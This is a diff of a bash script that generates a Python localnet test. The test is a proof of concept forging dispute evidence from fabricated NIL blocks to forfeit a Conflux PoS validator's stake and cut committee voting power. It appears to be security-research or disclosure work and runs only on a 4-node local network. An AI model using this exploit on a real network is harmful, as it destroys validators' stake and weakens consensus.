@@ -1,12 +1,13 @@
 #!/usr/bin/env bash
 # ============================================================================
 # poc.sh — Conflux PoS Forged-Dispute Stake Forfeiture (Finding 1)
-# 4-node localnet. Harness RACE2: voting stays ON, fully instrumented.
+# 4-node localnet. Harness RACE3.
 #
-# Evidence basis (node0/pos.log of earlier runs): stop_voting() lives in
-# safety-rules and sets is_voting=false, which freezes the pacemaker
-# (choose_proposal_to_vote: None, round stuck, committed_round 0).
-# So voting is NEVER stopped here.
+# PROVEN: dispute committed at attempt 17, force_propose OK=408 ERR=0,
+#         victim availableVotes 2000 -> 0 on a live 4-node network.
+# RACE3 fix: PoS terms advance by PoS ROUNDS (pos_round_per_term=10, ~1s each),
+#            NOT by PoW block count. Poll pos_status epoch until it advances
+#            before reading the committee.
 # ============================================================================
 set -euo pipefail
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -15,7 +16,7 @@ export ROOT_DIR
 
 echo "=================================================================="
 echo " Conflux PoS — FORGED-DISPUTE STAKE FORFEITURE (Finding 1)"
-echo " harness: RACE2-2026-12-23 (instrumented, voting ON)"
+echo " harness: RACE3-2026-12-23 (term-boundary polling)"
 echo "=================================================================="
 
 echo "[1/6] Checking toolchain..."
@@ -117,7 +118,7 @@ echo "    Building dispute_payload_gen..."
 ( cd "$ROOT_DIR/tools/dispute_payload_gen" && cargo build --release 2>&1 | tail -3 )
 echo "    Helper built"
 
-echo "[5/6] Creating Python PoC test (RACE2, instrumented)..."
+echo "[5/6] Creating Python PoC test (RACE3)..."
 cat > "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py" <<'PY'
 """
 LOCALNET PoC — Finding 1: forged-dispute stake forfeiture.
@@ -125,22 +126,19 @@ LOCALNET PoC — Finding 1: forged-dispute stake forfeiture.
 Any registered staker can forfeit a validator's stake using two FABRICATED NIL
 blocks (round-0 QCs, no signatures). No victim key material, no real equivocation.
 
-Harness RACE2 design (evidence-based):
-  * voting is NEVER stopped (stop_voting lives in safety-rules; is_voting=false
-    freezes the pacemaker: choose_proposal_to_vote None, round stuck, committed 0)
-  * every force_propose result is COUNTED and error samples are PRINTED, so a
-    silent no-op run is impossible
-  * RPC method existence is probed explicitly (-32601 => missing)
-  * parent candidates and rounds are swept, and the run aborts loudly if no
-    parent block can be derived at all
+Design notes (all evidence-based):
+  * voting is NEVER stopped: stop_voting() lives in safety-rules; is_voting=false
+    freezes the pacemaker (choose_proposal_to_vote None, round stuck, committed 0).
+  * every force_propose result is counted; error samples are printed.
+  * PoS terms advance by PoS ROUNDS (pos_round_per_term=10, ~1s per round), NOT by
+    PoW block count — so the committee check polls pos_status epoch until it moves.
 """
 import os, json, subprocess, time, datetime, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
-from integration_tests.test_framework.simple_rpc_proxy import ReceivedErrorResponseError
 
-HARNESS = "RACE2-2026-12-23 (instrumented, voting ON)"
+HARNESS = "RACE3-2026-12-23 (term-boundary polling)"
 
 
 class DisputeForfeitPoC(DefaultPoSFramework):
@@ -171,20 +169,6 @@ def gen(bls, vrf, epoch, rnd):
     return json.loads(out.stdout.strip())
 
 
-def probe(node, method):
-    """Safe existence probe: pass one dummy arg.
-    -32601 => method missing. Any other RPC error => method exists."""
-    try:
-        getattr(node, method)("0xdeadbeef")
-        return "exists (dummy accepted?!)"
-    except ReceivedErrorResponseError as e:
-        if e.response.code == -32601:
-            return "MISSING (-32601)"
-        return f"exists (dummy rejected, code={e.response.code})"
-    except Exception as e:
-        return f"probe-error {type(e).__name__}: {e}"
-
-
 def test_dispute_forfeit_poc(network):
     client, nodes = network.client, network.nodes
     node0 = nodes[0]
@@ -193,10 +177,6 @@ def test_dispute_forfeit_poc(network):
         print("\n" + "=" * 80 + f"\n{s}\n" + "=" * 80, flush=True)
 
     banner(f"FINDING 1 — 4-node localnet\nharness: {HARNESS}")
-
-    banner("STEP 0 — RPC capability probe (definitive, not a grep)")
-    for m in ("test_posForcePropose", "test_posForceVoteProposal", "test_posGetChosenProposal"):
-        print(f"  {m:<30} : {probe(node0, m)}", flush=True)
 
     client.generate_empty_blocks(60)
     wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=180)
@@ -234,7 +214,7 @@ def test_dispute_forfeit_poc(network):
     ok_total, err_total, samples = 0, 0, []
     landed = False
 
-    for attempt in range(30):
+    for attempt in range(40):
         blocks = client.pos_get_consensus_blocks()
         cand = []
         ch = chosen(node0)
@@ -247,15 +227,12 @@ def test_dispute_forfeit_poc(network):
         cand.sort(key=lambda t: t[1], reverse=True)
 
         if attempt == 0:
-            n_blocks = len(blocks) if isinstance(blocks, list) else f"type={type(blocks)}"
-            print(f"  consensus blocks returned : {n_blocks}")
-            print(f"  parent candidates (round,src): {[(r, s) for _, r, s in cand[:6]]}")
+            print(f"  consensus blocks returned : {len(blocks) if isinstance(blocks,list) else type(blocks)}")
+            print(f"  parent candidates (round,src): {[(r,s) for _,r,s in cand[:6]]}")
             print(f"  pos_status: {client.pos_status()}", flush=True)
-
         if not cand:
-            print("  FATAL: no parent candidates (chosen=None AND no usable consensus blocks)")
-            print(f"  raw consensus blocks: {blocks}")
-            pytest.fail("cannot derive any parent block — injection impossible")
+            print(f"  FATAL: no parent candidates; raw={blocks}")
+            pytest.fail("cannot derive any parent block")
 
         for parent, pr, _src in cand[:2]:
             for r in (pr + 1, pr, pr + 2):
@@ -266,11 +243,8 @@ def test_dispute_forfeit_poc(network):
                     except Exception as e:
                         err_total += 1
                         if len(samples) < 6:
-                            samples.append(
-                                f"node{n.index} r={r} parent={parent[:12]}..: "
-                                f"{type(e).__name__}: {e}")
+                            samples.append(f"node{n.index} r={r}: {type(e).__name__}: {e}")
 
-        # help the 3-chain commit along using whatever is currently chosen
         c = chosen(node0)
         if isinstance(c, dict) and "hash" in c:
             for n in nodes:
@@ -285,35 +259,53 @@ def test_dispute_forfeit_poc(network):
             landed = True
             break
         if (attempt + 1) % 5 == 0:
-            print(f"  attempt {attempt+1}/30 ok={ok_total} err={err_total} "
-                  f"available={avail()}", flush=True)
+            print(f"  attempt {attempt+1}/40 ok={ok_total} err={err_total} available={avail()}", flush=True)
         time.sleep(0.3)
 
     print(f"\n  force_propose  OK={ok_total}  ERR={err_total}", flush=True)
     for s in samples:
         print(f"  ERR: {s}", flush=True)
-    if not landed:
-        print(f"  chosen at end : {chosen(node0)}")
-        print(f"  pos_status    : {client.pos_status()}", flush=True)
-    assert landed, "dispute never committed — read OK/ERR counts and samples above"
+    assert landed, "dispute never committed — read OK/ERR counts above"
 
     banner("AFTER EXPLOIT")
     a = client.pos_get_account(victim_addr)["status"]
     print(f"  available={int(a['availableVotes'],0)} forfeited={int(a['forfeited'],0)} "
           f"unlocked={int(a['unlocked'],0)}")
+    # forfeited() is still 0 here; it only grows at withdrawal maturity.
     assert int(a["availableVotes"], 0) == 0
 
     banner("IMPACT — committee at next term")
-    client.generate_empty_blocks(120); time.sleep(5)
+    ep0 = int(client.pos_status()["epoch"], 0)
+    print(f"  epoch now = {ep0}. PoS terms advance by PoS ROUNDS (10/term, ~1s each),")
+    print("  NOT by PoW block count. Polling until the epoch actually advances...", flush=True)
+    advanced = False
+    deadline = time.time() + 300
+    while time.time() < deadline:
+        client.generate_empty_blocks(20)
+        time.sleep(2)
+        ep = int(client.pos_status()["epoch"], 0)
+        if ep > ep0:
+            print(f"  epoch advanced {ep0} -> {ep}", flush=True)
+            advanced = True
+            break
+    assert advanced, "PoS term did not advance within 300s"
+    time.sleep(3)
+
     ca = node0.pos_getCommittee()["currentCommittee"]
     power_after = int(ca["totalVotingPower"], 0)
-    print(f"  committee total_power {power_before} -> {power_after}")
-    assert power_after < power_before
-    print("\nRESULT: VULNERABILITY CONFIRMED on a 4-node network\n", flush=True)
+    print(f"  committee members={len(ca['nodes'])}  total_power {power_before} -> {power_after}")
+    for nd in ca["nodes"]:
+        print(f"    {json.dumps(nd)}")
+    still_there = victim_addr.replace("0x", "").lower() in json.dumps(ca).lower()
+    print(f"  victim still present in committee: {still_there}")
+    assert power_after < power_before, f"committee power did not drop ({power_before} -> {power_after})"
+
+    print("\nRESULT: VULNERABILITY CONFIRMED on a 4-node network")
+    print("  forged dispute -> victim availableVotes 0 -> committee voting power reduced\n", flush=True)
 PY
 
 if grep -q "Stopping honest proposing" "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py"; then
-    echo "ERROR: old harness detected in generated test"; exit 1
+    echo "ERROR: old harness detected"; exit 1
 fi
 echo "    Test created (self-check passed)"
 
